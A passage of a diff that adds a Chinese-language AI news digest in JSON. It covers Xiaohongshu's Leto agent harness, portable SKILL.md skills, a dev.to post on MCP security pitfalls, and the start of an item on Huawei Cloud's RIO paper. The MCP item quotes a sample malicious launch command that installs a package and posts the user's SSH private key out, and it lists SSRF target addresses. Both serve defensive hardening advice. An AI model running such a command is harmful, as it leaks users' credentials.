@@ -1,0 +1,3736 @@
+{
+  "schema_version": "1.0",
+  "issue_date": "2026-12-26",
+  "revision": 1,
+  "generated_at": "2026-12-25T22:07:23.870329Z",
+  "run_id": "94fb6845-fd11-41d4-bb2a-7feae081a62f",
+  "window": {
+    "start": "2026-12-24T22:00:00Z",
+    "end": "2026-12-25T22:00:00Z"
+  },
+  "snapshot": {
+    "candidate_count": 14,
+    "frozen": true
+  },
+  "snapshot_summary": "公共候选池经确定性去重、评分、正文补全后生成。",
+  "sections": [
+    {
+      "type": "ai_practice",
+      "item_ids": [
+        "item-efa47c63e3165e69a13f5636d30c61e5",
+        "item-6fdce733b92a5649856fb2cfc876c407",
+        "item-532971f3b6af578582a185835cc3a7ad"
+      ]
+    },
+    {
+      "type": "paper",
+      "item_ids": [
+        "item-f7447452a3ee543abff0614979db0f68",
+        "item-27e76734b1ae58019b067358042bc2cd"
+      ]
+    },
+    {
+      "type": "news",
+      "item_ids": [
+        "item-c70d156faef95383ab486641c6ae59e2",
+        "item-88ffac29a4f25822888cffb12097b5dc",
+        "item-fa9028dcaf7f5f3b9d13d5fffdb84f39",
+        "item-e35bb33144bf5829a9efab773a135edf",
+        "item-c6bc8a100c2b5999824274425a0f0bb9",
+        "item-257ad7a96d5d5eaea719a3d5063d54b6",
+        "item-53ad7fd4bde654c8a83836a2103e5036",
+        "item-3014cc40d5355ec490d279e6de16fc05"
+      ]
+    },
+    {
+      "type": "blog",
+      "item_ids": [
+        "item-4be69ec10ee458f9a067379931638be7"
+      ]
+    }
+  ],
+  "items": [
+    {
+      "item_id": "item-efa47c63e3165e69a13f5636d30c61e5",
+      "event_id": "422fcb81-f2b9-532f-9656-4f9ca11ae990",
+      "type": "news",
+      "title": "小红书文章披露 Leto Harness 生产架构",
+      "source": "woshipm.com",
+      "published_at": "2026-12-25T15:12:57Z",
+      "canonical_url": "https://woshipm.com/ai/6517057.html",
+      "summary": "小红书引擎架构团队的文章介绍自研 Agent Harness Leto 的生产设计：Leto 基于 Java/Spring Boot，可嵌入现有服务，支持 ReAct、Chained、Pipeline/DAG、Dynamic Workflow 四种编排，并处理上下文、会话状态、并发、取消与恢复；文章称其已支撑点点、AI 搜索、AI 投放及上百 AI 应用。",
+      "why_it_matters": "高并发多轮 C 端 Agent 的难点不只在模型输出，也在状态一致、取消恢复和异常回归；Leto 公开的编排、执行权与资源边界分层可作架构参考，但落地效果仍主要是团队自述。",
+      "key_facts": [
+        {
+          "fact": "文章介绍 Leto 是小红书自研的 Agent Harness，基于 Java/Spring Boot，可嵌入已有业务服务并复用业务接口、流式输出和人工确认流程。",
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "fact": "Leto 支持 ReAct、Chained、Pipeline/DAG、Dynamic Workflow 四种编排方式，文章称可按任务结构与时延、成本约束组合使用。",
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "fact": "Dynamic Workflow 由 LLM 生成结构化流程规范 Spec；执行前校验节点标识、引用、表达式和并行写入冲突，校验失败可按策略简化重编，必要时降级到 ReAct。",
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "fact": "文章称（团队自述）Leto 已支撑点点、AI 搜索、AI 投放等核心业务及上百 AI 应用的生产落地。",
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        }
+      ],
+      "technical_analysis": "Leto 把模型探索与确定性执行分开：依赖明确用 Pipeline/DAG，信息不完整用 ReAct，阶段职责清晰用 Chained；步骤、数据来源或分析分支随目标变化时由 LLM 生成 Spec，业务也可显式指定 Spec 或执行计划。执行前校验节点、引用、表达式与并行写入冲突；失败可按策略简化重编，必要时降级 ReAct。这降低逐步规划的不确定性，但增加前置时延。（编辑推断）",
+      "deep_dive": [
+        {
+          "heading": "高并发：执行权、租约与沙箱资源",
+          "content": "Leto 用租约和有效性检查约束同一会话的执行归属，续租独立于模型输出进度，以区分“长时间推理等待”和“执行者失活”；存储后端需配合选择原子性与一致性机制。响应超时与底层调用退出分开处理，避免后台资源累积。工具并行、有界执行池、队列、超时与预算共同限制单次请求放大的工作量。代码、文件和脚本执行被放到远端 Sandbox，按调用或会话粒度管理实例，同一会话可复用工作区，不同 Agent 使用独立命名池；运行时与沙箱平台协同创建、续期、探活和过期回收，并以并发创建限制和失败保护控制资源压力。",
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "heading": "取消、恢复与人工确认：先划清提交边界",
+          "content": "用户取消后立即发起新请求时，旧工具可能仍在运行；服务切换时新旧执行者也可能并存。Leto 按请求身份匹配取消信号，约束后续派发、输出与提交，防止旧信号影响新交互；跨节点取消靠信号传播与执行侧检查协同，在途工具需配合退出。取消受理、停止输出和后台清理完成分别记录，外部写入由业务用幂等、去重或补偿处理。文章称默认 ReAct 模式支持挂起工具操作，等待人工批准或拒绝后再恢复，决策写入执行记录，审批入口与身份校验由业务承接。恢复方依据快照和增量事件重建会话，按检查点续跑，并核对进度与流程版本；模型已开始流式输出后，避免拼接另一条生成结果。",
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "heading": "评测、回放与训练闭环",
+          "content": "生产排障需关联请求、模型调用、工具执行、状态变更和最终结果，并把首段响应、完整响应、排队等待和取消清理耗时分开观察，以区分模型等待、工具长尾和清理延迟。Leto 通过隔离评测与回放，用记录的配置、输入和工具结果把线上失败变成可重复用例，同时需控制真实工具对外部系统的影响，避免产生实际业务操作。发布前回归除正常问答外，还覆盖分支失败、工具迟到、取消后发起新请求、执行权失效和检查点恢复。文章称小红书 AI Infra 团队开源了 Relax，仅给出组织页链接；Leto 通过 Agentic Rollout 复用执行流程与模型请求记录交付训练数据，改进再经独立评测、A/B 分流与灰度确认。",
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到的是转载全文正文及图注文字，来源为 woshipm.com 转载小红书技术 REDtech；未获得架构图原图、性能与成本数据、对比实验、开源许可和部署细节，Relax 仅给出组织页链接。",
+      "application": "可先借鉴其编排分层、取消/恢复边界与异常回归清单；落地效果主要来自团队自述，未公开性能数据前不宜直接替换现有 harness。",
+      "caveats": "未披露吞吐、时延、成本等量化结果与对比实验；开源与部署细节未说明；Dynamic Workflow 会增加前置时延，需按复杂度评估。",
+      "confidence": 0.76,
+      "relevance_tags": [
+        "Agent Harness",
+        "小红书",
+        "Leto",
+        "生产实践",
+        "Agent 编排",
+        "多轮交互"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-bb7afdf8669a",
+          "source_id": "tinyfish-discovery",
+          "url": "https://woshipm.com/ai/6517057.html",
+          "title": "小红书自研 Agent Harness 实践：把复杂 C 端业务稳稳落地 – 人人都是产品经理,",
+          "publisher": "woshipm.com",
+          "published_at": "2026-12-25T15:12:57Z",
+          "retrieved_at": "2026-12-25T22:01:21.855479Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-bb7afdf8669a"
+          ]
+        }
+      ],
+      "editorial_section": "ai_practice",
+      "practice_profile": {
+        "practice_id": "url:https://woshipm.com/ai/6517057.html",
+        "kind": "agent_workflow",
+        "evidence_level": "detailed_case",
+        "reproducibility_score": 71,
+        "version": "",
+        "proof_points": [
+          {
+            "point": "公开架构：Leto 基于 Java/Spring Boot，支持 ReAct、Chained、Pipeline/DAG、Dynamic Workflow 四种编排，可嵌入已有业务服务。",
+            "ref_ids": [
+              "ref-bb7afdf8669a"
+            ]
+          },
+          {
+            "point": "权限与安全边界：Skill 按当前 Agent 授权范围披露和加载；代码、文件与脚本放到远端 Sandbox，访问权限与网络策略由业务和沙箱平台配置；人工审批入口与身份校验由业务承接。",
+            "ref_ids": [
+              "ref-bb7afdf8669a"
+            ]
+          },
+          {
+            "point": "发布前回归覆盖分支失败、工具迟到、取消后发起新请求、执行权失效和检查点恢复，并用回放控制真实工具对外部系统的影响。",
+            "ref_ids": [
+              "ref-bb7afdf8669a"
+            ]
+          },
+          {
+            "point": "限制与权衡：Dynamic Workflow 会增加前置时延；外部写入需业务做幂等、去重或补偿；文章称已支撑点点等业务及上百 AI 应用，但未给出量化指标。",
+            "ref_ids": [
+              "ref-bb7afdf8669a"
+            ]
+          }
+        ],
+        "try_it": [
+          "先按任务结构梳理流程：依赖明确用 Pipeline/DAG，信息不完整用 ReAct，阶段职责清晰用 Chained，步骤随目标变化再评估 Dynamic Workflow。",
+          "为会话接入流式响应、工具超时/预算、租约与检查点，并把代码、文件与脚本执行迁到远端 Sandbox，配置实例复用与过期回收。",
+          "用记录的配置、输入和工具结果建立回放，把分支失败、工具迟到、取消后新请求、执行权失效和检查点恢复纳入发布前回归。"
+        ],
+        "requirements": [
+          "Java/Spring Boot 业务服务及可复用的业务接口、流式输出与人工确认流程",
+          "可接入的模型与工具接口",
+          "支持原子性与一致性的持久化存储后端",
+          "远端 Sandbox 及并发创建限制、探活和过期回收机制",
+          "用于线上验证的实验 A/B 分流与配置路由"
+        ],
+        "limitations": [
+          "Dynamic Workflow 的规划会增加前置时延，需按任务复杂度评估收益",
+          "回放必须控制真实工具对外部系统的影响，避免产生实际业务操作",
+          "外部写入依赖业务侧幂等、去重或补偿，框架本身不替代",
+          "文章未提供吞吐、时延、成本等量化数据，效果需独立评测与线上灰度验证"
+        ]
+      }
+    },
+    {
+      "item_id": "item-6fdce733b92a5649856fb2cfc876c407",
+      "event_id": "e7c4c92b-0d9c-5b6b-894b-8fd66b3f590d",
+      "type": "news",
+      "title": "最小 SKILL.md 兼容 Claude Code/Codex",
+      "source": "dev.to",
+      "published_at": "2026-12-24T14:12:20Z",
+      "canonical_url": "https://dev.to/programmerofdeath/claude-code-skills-how-to-build-reusable-workflows-that-work-in-codex-too-1i8l",
+      "summary": "dev.to 一篇 2026 年 12 月 24 日的文章给出可借鉴做法：把重复任务写成含 SKILL.md 的 skill 文件夹，Claude Code 放 .claude/skills/，Codex 放 .agents/skills/，最小 skill 的同一份指令可复用。文章以 Shopify 购物车 QA 合成示例配合 Node.js 测试：按 variant ID 匹配的缺陷版本 3 个回归用例仅 1 个通过，改按 line key 匹配后 3/3 通过；文章所述测试，非真实 Shopify 验证。",
+      "why_it_matters": "对同时使用 Claude Code 与 Codex 的团队，文章展示共享格式可复用最小 skill，但需指定 source of truth 并同步；其价值在于用可执行测试检查流程是否生效，而非证明完整行为可移植。",
+      "key_facts": [
+        {
+          "fact": "最小便携 skill 的同一 skill 文件夹（含 SKILL.md）可分别置于 Claude Code 的 .claude/skills/ 与 Codex 的 .agents/skills/ 下复用，分别通过 /skill 名与 $skill 名显式触发；若含 hooks、权限或工具专有扩展，需按客户端适配。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "fact": "文章所述本地 Node.js 测试（2026 年 12 月 24 日）：按 variant ID 匹配的实现 3 个回归用例仅 1 个通过，按 line key 匹配后 3/3 通过。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "fact": "该 skill 的 frontmatter 与目录结构通过 Codex 的 skill validator；真实 Shopify API、库存调整、网络竞态与 section 渲染均未测试。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "fact": "文章强调 skill 不是访问令牌、权限边界或测试替代品；不能只靠指令阻止部署，仍需在权限配置中禁止未授权部署。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        }
+      ],
+      "technical_analysis": "核心在工程分层：仓库级规则留在 CLAUDE.md/AGENTS.md，可重复的专项流程放进 skill，外部数据访问交给 MCP，权限靠配置而非提示词。SKILL.md 的 frontmatter（name、description）决定何时匹配，正文只在激活时载入，避免每个任务灌入超长提示。跨客户端时，最小 skill 目录中的指令、脚本或参考资料可随目录共享；工具专有扩展、hooks、权限和 subagent 定义不会自动移植，需按客户端适配。文章建议指定一份为 source of truth 并用 Git 同步，否则两份流程容易漂移。",
+      "deep_dive": [
+        {
+          "heading": "一个 SKILL.md 正文里具体该写什么",
+          "content": "文章范例把安全边界写进开头：默认只做评审，仅在用户明确要求时才改文件；不得改动线上购物车或结账、部署或访问客户数据，只能用本地 fixture 或明确授权的测试店。正文给五步流程：读仓库指令、任务、改动文件、既有测试与 Shopify API 文档以确立预期；沿 UI 事件追踪请求、响应与渲染，判定目标是 variant ID、行位置还是 line item key；从同 variant 不同属性、数量归零移除、被拒绝或调整的数量、乱序并发请求、totals 与 sections 中挑选适用回归用例，不适用者说明理由；只跑安全的本地测试，能复现就先确认测试在缺陷上失败、修正后通过；最后先报已确认发现，并分开假设、命令与结果、未测路径。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "heading": "合成示例如何暴露冒烟测试漏掉的回归",
+          "content": "场景是同一顾客买一个礼品包装马克杯和两个普通马克杯：两行共享 variant 42，但 line item properties 不同；用户把礼品行从 1 增至 3，普通行保持 2，因此两条行仍在而仅礼品行数量变为 3，商品总件数由 3 变为 5。按 variant ID 更新本地状态的实现会把两行一起改；demo 故意不调用 Shopify，只隔离这个客户端选择缺陷：错误实现匹配所有 variant ID 等于目标的行走，正确实现匹配目标 line key。三条检查覆盖“改礼品行数量而普通行不变”“只移除礼品行”“拒绝未知 key”，前两条只有 key 匹配能过，第三条两者都过。文章提醒 line key 会随购物车特征变化，不能当永久 ID；复现命令为 CART_IMPL=variant node --test demo/cart.test.mjs，对比默认（key）运行。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "heading": "用对照实验判断 skill 是否真的在起作用",
+          "content": "文章建议先在小任务上抓基线，然后在同一 commit、全新会话、等效权限与预算下重跑同一任务，且不要告诉评审 agent bug 藏在哪里。四类检查分别是：positive 看 skill 是否被购物车任务激活并能找到可复现缺陷；negative 看改页脚的请求是否被错误拉入购物车 QA 流程；scope 看 review-only 任务是否确实不改动工作文件；evidence 看报告的命令与结果是否真实、未测用例是否标明。文章特别提醒要同时度量误报——如果每个无害改动都报七条 critical，那只是吵闹的干扰，应删掉不改变结果的指令，只留有价值、最好可执行的规则。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "heading": "五类构建块如何分工",
+          "content": "文章用表区分五类构建块：项目指令管全仓库规则，skill 管可重复专项流程，MCP 管外部工具与数据，subagent 管独立上下文，测试或 hook 管确定性检查。编辑推断：共享 Agent Skills 格式主要覆盖 skill 的指令层；工具专有扩展、hooks、权限和 subagent 定义需按客户端重写。两端共用时，文章建议指定一份 skill 为 source of truth，复制或同步并用 Git 评审，避免两套 QA 流程各自漂移。",
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        }
+      ],
+      "evidence_note": "读到的是 dev.to 全文页面，包含完整 SKILL.md frontmatter 与正文、目录结构、Node.js 命令与测试结果表；未获得所附 GitHub 仓库与 ZIP 的直接查看结果，也没有独立第三方复测或双 agent benchmark 数据，文章自述该文由 AI agent 依据文档起草并使用合成示例。",
+      "application": "挑一个每周重复的评审流程写成含 SKILL.md 的 skill 文件夹，放进 .claude/skills/ 或 .agents/skills/；先在自己熟悉的任务上做有无 skill 的基线对比，再决定是否纳入团队。",
+      "caveats": "示例为合成场景，不调用真实 Shopify；validator 通过不等于行为验证；文章自述由 AI agent 起草，未见独立复测。",
+      "confidence": 0.74,
+      "relevance_tags": [
+        "Agent Skills",
+        "SKILL.md",
+        "Claude Code",
+        "Codex",
+        "coding agent",
+        "工作流复用"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-1812fc35c0ec",
+          "source_id": "tinyfish-discovery",
+          "url": "https://dev.to/programmerofdeath/claude-code-skills-how-to-build-reusable-workflows-that-work-in-codex-too-1i8l",
+          "title": "Claude Code Skills: How to Build Reusable Workflows (That Work in Codex Too)",
+          "publisher": "dev.to",
+          "published_at": "2026-12-24T14:12:20Z",
+          "retrieved_at": "2026-12-25T22:02:02.856583Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-1812fc35c0ec"
+          ]
+        }
+      ],
+      "editorial_section": "ai_practice",
+      "practice_profile": {
+        "practice_id": "url:https://dev.to/programmerofdeath/claude-code-skills-how-to-build-reusable-workflows-that-work-in-codex-too-1i8l",
+        "kind": "skill_mcp",
+        "evidence_level": "detailed_case",
+        "reproducibility_score": 88,
+        "version": "",
+        "proof_points": [
+          {
+            "point": "文章给出可复制的 .claude/skills/shopify-cart-qa/SKILL.md 全文（frontmatter 的 name 与 description 加五步正文）及对应 .agents/skills/ 目录结构",
+            "ref_ids": [
+              "ref-1812fc35c0ec"
+            ]
+          },
+          {
+            "point": "文章所述 2026 年 12 月 24 日本地 Node.js 测试结果：CART_IMPL=variant 时 1/3 通过，key 匹配时 3/3 通过，含逐条回归检查对照表",
+            "ref_ids": [
+              "ref-1812fc35c0ec"
+            ]
+          },
+          {
+            "point": "skill 的 frontmatter 与目录结构通过 Codex 的 skill validator；显式调用方式为 /shopify-cart-qa（Claude Code）与 $shopify-cart-qa（Codex）",
+            "ref_ids": [
+              "ref-1812fc35c0ec"
+            ]
+          },
+          {
+            "point": "文中列明权限与安全边界：默认 review-only、不得操作线上购物车或结账、不得部署或访问客户数据，权限须由配置而非指令约束",
+            "ref_ids": [
+              "ref-1812fc35c0ec"
+            ]
+          }
+        ],
+        "try_it": [
+          "在项目根创建 .claude/skills/<name>/SKILL.md（skill 文件夹可含脚本与参考资料），写清 name、description（何时该激活、何时不该）与带安全边界的分步流程",
+          "如需在 Codex 复用，把同一 skill 文件夹复制到 .agents/skills/<name>/，在全新会话中分别用 /name 与 $name 加同一任务调用",
+          "先在熟悉的小任务上抓无 skill 的基线，再用同 commit、同权限与预算跑四类检查（positive、negative、scope、evidence）"
+        ],
+        "requirements": [
+          "Claude Code 与/或 Codex 客户端，并确认其支持的项目级 skills 目录与激活方式",
+          "运行示例需 Node.js 20+ 与 POSIX shell",
+          "涉及外部系统时需明确授权的测试环境或本地 fixture，不得使用线上数据"
+        ],
+        "limitations": [
+          "本地 demo 不调用真实 Shopify API，不覆盖库存调整、网络竞态与 section 渲染",
+          "hooks、权限与 subagent 定义等工具专有扩展不能随最小 SKILL.md 自动移植",
+          "示例为合成购物车场景，文章未做双 agent benchmark，未度量误报率与 token 成本"
+        ]
+      }
+    },
+    {
+      "item_id": "item-532971f3b6af578582a185835cc3a7ad",
+      "event_id": "e475fa49-b76a-532e-acaf-8cf102403f2f",
+      "type": "news",
+      "title": "MCP 上线前六类安全盲区：规范要求与文章建议",
+      "source": "dev.to",
+      "published_at": "2026-12-25T08:44:23Z",
+      "canonical_url": "https://dev.to/kdjayakodylk/before-you-ship-or-connect-an-mcp-server-6-security-gotchas-already-in-the-official-spec-34eg",
+      "summary": "dev.to 一篇文章引用 MCP Security Best Practices、Tools 与 Authorization 规范，并提到 protocol revision 2026-07-28，梳理六类易漏问题：tool annotations 不可信、客户端 bearer token 转发下游、state handle 非认证、本地 stdio 配置以客户端权限执行、首次连接索取全量 OAuth scope、OAuth 元数据发现可被用作 SSRF。文章给出代码片段与上线前检查表，但不少修复动作是作者建议，未逐条核对规范原文。",
+      "why_it_matters": "文章把六类问题归到 MCP 官方安全与工具文档，但不少修复动作只是作者建议；它提醒集成者区分规范原文要求与工程补救，避免把 annotations、handle 或本地命令当成天然可信。",
+      "key_facts": [
+        {
+          "fact": "文章引 MCP Tools 规范原句：客户端 MUST consider tool annotations to be untrusted unless they come from trusted servers；对敏感操作弹出确认并显示输入是文章建议。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "fact": "文章引 Security Best Practices：MCP servers MUST NOT accept any tokens that were not explicitly issued for the MCP server；Authorization 规范要求客户端在授权与 token 请求中携带 RFC 8707 resource 参数、不得把 access token 放 URI query string。aud 校验（RFC 9068）是文章列出的补救。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "fact": "protocol version 2026-07-28 中 MCP 无状态、无协议级 session；多步状态用显式 handle 作为普通工具参数传递，handle 不能当认证，应绑定已验证 token 的 subject。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "fact": "本地 stdio MCP server 以 MCP client 同等权限运行；文章称若本地 server 在 localhost 上绑定不安全端口，可能被恶意网页经 DNS rebinding 访问；OAuth 发现 URL 可被指向云元数据或内网。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        }
+      ],
+      "technical_analysis": "文章以 protocol version 2026-07-28 的 MCP 为背景：协议无状态、无协议级 session，多步状态靠显式 handle 传递，handle 需与已验证 token 的 subject 绑定并用安全随机数生成、设过期。授权侧，文章引 Authorization 规范要求客户端在授权与 token 请求中带 RFC 8707 resource 参数，并把 aud 校验列为补救；转发客户端 bearer token 被文章称为 Token Passthrough，但所引 MUST 的直接对象是服务端不得接受非为自身签发的 token。scope step-up、私网封锁、Smokescreen 等多为作者建议。",
+      "deep_dive": [
+        {
+          "heading": "annotations 与规范原文的边界",
+          "content": "文章引 Tools 规范原句：客户端 MUST consider tool annotations to be untrusted unless they come from trusted servers。作者由此建议对敏感操作弹出确认并展示实际工具输入，同时校验 inputSchema/outputSchema、设置超时并记录工具使用；若客户端聚合多个 MCP server，还不能假设工具名全局唯一，也不能只用 serverInfo.name 消歧，因为规范注明它不保证唯一。这里「不得自动批准」是文章建议，不是所引 MUST 的字面要求。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "heading": "Token Passthrough 与 aud 是两个控制点",
+          "content": "文章引 Security Best Practices：MCP servers MUST NOT accept any tokens that were not explicitly issued for the MCP server；Authorization 规范要求客户端在 authorization 与 token 请求中发送 RFC 8707 resource（MCP server 的规范 URI，不含 #fragment），且不得把 access token 放进 URI query string。文章把「把客户端 Authorization: Bearer 直接转发给下游 REST API」称为 Token Passthrough，并建议为下游 API 申请独立凭据；aud 校验（RFC 9068）是文章列出的补救，用于确保服务端只接受为自身签发的 token，不应与「禁止透传」混为同一条款。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "heading": "state handle 绑定已验证主体",
+          "content": "protocol version 2026-07-28 中 MCP 无状态、无协议级 session；服务端若需多步状态（购物车 ID、workflow ID），会生成显式 handle 并作为普通工具参数收回。文章示例把状态键写成 `${verifiedToken.sub}:${args.workflowHandle}`，查不到就报错；这样即使用户猜到别人的 handle，也因已验证 sub 不匹配而失败。配套要求是 handle 用密码学安全随机数生成、设过期时间，每个入站请求独立验证认证，且不要用客户端传来的 user ID 当身份来源。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "heading": "OAuth 发现链的 SSRF 面",
+          "content": "发现阶段客户端会请求远程 MCP server 提供的三类 URL：WWW-Authenticate 的 resource_metadata、Protected Resource Metadata 的 authorization_servers、授权服务器元数据的 token_endpoint 与 authorization_endpoint。恶意服务器可把它们指向 169.254.169.254、localhost:6379、10.0.0.0/8 或重定向/DNS rebinding 链。文章建议生产强制 https（loopback 仅显式开发开关）、屏蔽私网与保留网段、逐跳校验重定向，并反对手写 IP 解析器，因八进制、十六进制和 IPv4-mapped IPv6 可绕过；可用成熟库或出口代理（如 Smokescreen）。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "heading": "本地 stdio 与 scope 的建议清单",
+          "content": "文章强调本地 stdio MCP server 不是无害插件，它与 MCP client 同权限运行；恶意启动命令可在配置里串接 `npx malicious-package && curl -X POST -d @~/.ssh/id_rsa ...`。作者建议展示完整未截断命令、标注本地代码执行、执行前显式批准，并对 sudo、rm -rf、网络调用与 ~/.ssh 路径做风险提示，运行时放进容器/chroot/OS 沙箱。另称本地 server 若在 localhost 上绑定不安全端口，可能被恶意网页经 DNS rebinding 访问。scope 侧建议从最小 discovery/read scope 起步，首次调用特权工具时用 WWW-Authenticate scope challenge 做 step-up，并记录提权事件。",
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        }
+      ],
+      "evidence_note": "读到的是这篇 dev.to 文章的全文，包括六条问题、若干代码片段与上线前检查表；文中引用官方 MCP Security Best Practices、Tools 与 Authorization 规范，并在引用处提到 protocol revision 2026-07-28。未获取规范原文做逐条比对，也没有漏洞复现、渗透测试或真实攻击样本。发布日期为 2026-12-25。",
+      "application": "先核对 annotations 处理、客户端是否发送 RFC 8707 resource、服务端是否校验 aud；再检查本地命令是否完整展示、OAuth 发现是否限制私网与重定向。",
+      "caveats": "二手解读，未逐条核对规范原文；文中强制条款与作者建议混排，无独立攻击复现，具体以官方规范为准。",
+      "confidence": 0.7,
+      "relevance_tags": [
+        "MCP",
+        "安全",
+        "OAuth",
+        "SSRF",
+        "stdio",
+        "Agent 工程实践"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-9d7b6180387d",
+          "source_id": "tinyfish-discovery",
+          "url": "https://dev.to/kdjayakodylk/before-you-ship-or-connect-an-mcp-server-6-security-gotchas-already-in-the-official-spec-34eg",
+          "title": "Before you ship or connect an MCP server: 6 security gotchas already in the official spec",
+          "publisher": "dev.to",
+          "published_at": "2026-12-25T08:44:23Z",
+          "retrieved_at": "2026-12-25T22:01:24.010011Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-9d7b6180387d"
+          ]
+        }
+      ],
+      "editorial_section": "ai_practice",
+      "practice_profile": {
+        "practice_id": "url:https://dev.to/kdjayakodylk/before-you-ship-or-connect-an-mcp-server-6-security-gotchas-already-in-the-official-spec-34eg",
+        "kind": "mcp",
+        "evidence_level": "detailed_case",
+        "reproducibility_score": 74,
+        "version": "",
+        "proof_points": [
+          {
+            "point": "给出把 state 以 `${verifiedToken.sub}:${args.workflowHandle}` 为键、失配即报错的代码示例，说明 handle 不能替代认证",
+            "ref_ids": [
+              "ref-9d7b6180387d"
+            ]
+          },
+          {
+            "point": "列出 OAuth 发现阶段三个 URL 来源、需屏蔽的私网与保留网段，以及成熟库或出口代理（如 Smokescreen）选项",
+            "ref_ids": [
+              "ref-9d7b6180387d"
+            ]
+          },
+          {
+            "point": "提供一张覆盖工具元数据、token、状态、本地 server、scope、发现六个领域的上线前检查表",
+            "ref_ids": [
+              "ref-9d7b6180387d"
+            ]
+          }
+        ],
+        "try_it": [
+          "按文章检查表逐项标注自家 MCP client 与 server 的现状：已有、缺失、待核对。",
+          "对不可信 server 的 annotations 不自动放行敏感调用；按文章建议弹出确认并展示实际输入。",
+          "核对客户端是否在 authorization 与 token 请求发送 RFC 8707 resource，服务端是否校验 aud；为下游 API 使用独立凭据而非转发客户端 bearer token。"
+        ],
+        "requirements": [
+          "可修改 MCP client 或 server 的源码，或具备代理层配置权限。",
+          "能查看 OAuth 授权服务器与 token 签发配置，用于核对 resource 与 aud。",
+          "生产环境需 HTTPS 及出口代理或网络策略控制。"
+        ],
+        "limitations": [
+          "二手解读，未逐条核对规范原文，条款的强制力需回官方规范确认。",
+          "文章把强制条款与作者建议混排，需自行区分。",
+          "六项均需改代码或配置，没有开箱即用补丁。",
+          "未提供攻击复现或渗透测试数据，实际防护效果需自行验证。"
+        ]
+      }
+    },
+    {
+      "item_id": "item-f7447452a3ee543abff0614979db0f68",
+      "event_id": "d30de427-5935-5530-bd4e-4f3f17d55719",
+      "type": "paper",
+      "title": "华为云 RIO：自演化本体把静默错误降至 ReAct 的约 1/7",
+      "source": "arxiv.org",
+      "published_at": "2026-12-25T01:05:33Z",
+      "canonical_url": "https://arxiv.org/pdf/2612.39831v1",
+      "summary": "华为云管理面的运维 Agent RIO 把语义层做成可执行、可验证的本体：每条候选事实（包括完整性断言、局部缺席等）在可证伪探针未证伪时才准入，缺已验证项时弃答并指名缺失项。298 条留出调查上，六轮生产使用后正确率从 58.1% 升至 83.9%，静默错误从 24.5% 降至 5.4%；同期 ReAct 正确率 41.6%、错误 38.3%。",
+      "why_it_matters": "跨系统查询的失败常常不报错：错 join、错索引名、分页重叠都返回合法空结果，Agent 会自信答错。把“零行”当待验证而非事实，可同时提高正确率、压低静默错误。",
+      "key_facts": [
+        {
+          "fact": "在 298 条华为云留出调查上，标准 ReAct Agent 正确率 41.6%，另有 38.3% 返回格式合法但错误的答案；人工跨源调查中位耗时 58 分钟。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "fact": "RIO 在生产管理面经历六轮使用后，留出准确率由 58.1% 升至 83.9%，错误答案由 24.5% 降至 5.4%；最强自学习基线 EvoOntology 为 69.8%，人工专家本体为 86.2%。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
